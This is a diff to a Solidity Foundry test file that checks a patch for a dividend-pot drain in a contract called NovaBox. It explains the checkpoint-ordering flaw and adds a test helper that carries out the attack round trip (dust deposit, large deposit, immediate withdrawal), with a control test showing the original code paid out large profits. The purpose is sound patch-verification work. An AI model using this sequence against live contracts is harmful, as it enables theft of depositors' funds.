@@ -6,11 +6,13 @@ import "./NovaBox_exp.sol";
 
 // Patch verification for the NovaBox (June 2026) dividend-pot drain.
 //
-// The fix (patch/fix.diff): addToList() sets a newly listed address's four
-// last*DivPoints checkpoints to the current total*DivPoints. Before, the checkpoints
-// were only written by updateAccount(), which the ETH fallback runs BEFORE
-// distributeEth() raises the totals with the deposit's own fee, so a new member was
-// immediately owed that jump. The patched runtime in patch/runtime/<address>.hex is
+// The fix (patch/fix.diff): the ETH fallback and depositTokens() call
+// updateAccount(sender) AFTER distributeEth()/distributeTokens() instead of before.
+// Before, every deposit saved the depositor's dividend checkpoints, then raised the
+// totals with the deposit's own fee (divided by the OLD _totalWei/_totalTokens), and
+// only then grew the depositor's contribution, so the next settlement paid the whole
+// new contribution on the fee the deposit itself created. This holds for new and
+// already-listed depositors alike. The patched runtime in patch/runtime/<address>.hex is
 // the patched source (patch/src/NovaBox.sol) compiled with the on-chain contract's
 // exact compiler settings; it is built by crypto-training's
 // scripts/build-poc-patch.mjs and is the same code the EVM Playground runs in
@@ -87,7 +89,7 @@ contract NovaBoxPatchTest is Test {
         assertEq(uint256(vm.load(VULNERABLE_CONTRACT, bytes32(uint256(6)))), listedBefore, "investor list unchanged");
     }
 
-    /// Patched: the helper's join no longer creates a dividend claim. Simulates the attack
+    /// Patched: a new member's join no longer creates a dividend claim. Simulates the attack
     /// steps directly from an EOA (no flash loan) to show the owed amount is zero.
     function test_patched_newMemberOwesNoBacklog() public {
         _applyPatch();
@@ -145,5 +147,49 @@ contract NovaBoxPatchTest is Test {
         vm.prank(alice, alice);
         BOX.withdrawEth(credited);
         assertEq(alice.balance - balBefore, owed + credited * 89 / 100, "dividend paid with the withdrawal");
+    }
+
+    /// The variant an "on first listing only" fix misses: join with dust, then make the
+    /// large deposit as an already-listed member and withdraw it at once.
+    /// Returns the ETH the member got back from the large deposit (settlement + withdrawal).
+    function _listedMemberLargeDepositRoundTrip(address who) internal returns (uint256 returned, uint256 credited) {
+        deal(NOVA, who, NOVA_SEED);
+        vm.deal(who, FLASH_AMOUNT + 0.01 ether);
+
+        vm.startPrank(who, who);
+        INovaToken(NOVA).approve(VULNERABLE_CONTRACT, NOVA_SEED);
+        BOX.depositTokens(who, 0);
+        (bool ok,) = VULNERABLE_CONTRACT.call{value: 0.01 ether}(""); // dust deposit: now listed
+        assertTrue(ok, "dust deposit");
+        assertTrue(BOX.addedToList(who), "listed after the dust deposit");
+
+        uint256 balBefore = who.balance;
+        (ok,) = VULNERABLE_CONTRACT.call{value: FLASH_AMOUNT}(""); // large deposit as a listed member
+        assertTrue(ok, "large deposit");
+        credited = BOX.contributionsEth(who);
+        BOX.withdrawEth(credited);
+        vm.stopPrank();
+        returned = who.balance + FLASH_AMOUNT - balBefore;
+    }
+
+    /// Control: on the original code an already-listed member is paid on its own deposit's fee.
+    function test_vulnerable_existingMemberLargeDepositProfits() public {
+        address carol = makeAddr("carol");
+        (uint256 returned,) = _listedMemberLargeDepositRoundTrip(carol);
+        emit log_named_decimal_uint("vulnerable: listed member deposited", FLASH_AMOUNT, 18);
+        emit log_named_decimal_uint("vulnerable: listed member got back", returned, 18);
+        assertGt(returned, FLASH_AMOUNT + 56 ether, "original code pays the self-created fee jump");
+    }
+
+    /// Patched: the same round trip by an already-listed member returns only 89% of its
+    /// credit plus its share of its own deposit's fee on the dust it held before.
+    function test_patched_existingMemberLargeDepositNoProfit() public {
+        _applyPatch();
+        address carol = makeAddr("carol");
+        (uint256 returned, uint256 credited) = _listedMemberLargeDepositRoundTrip(carol);
+        emit log_named_decimal_uint("patched: listed member deposited", FLASH_AMOUNT, 18);
+        emit log_named_decimal_uint("patched: listed member got back", returned, 18);
+        assertLt(returned, FLASH_AMOUNT, "no profit from depositing and withdrawing at once");
+        assertLe(returned, credited * 89 / 100 + 0.01 ether, "89% of the credit plus a dust-sized dividend");
     }
 }
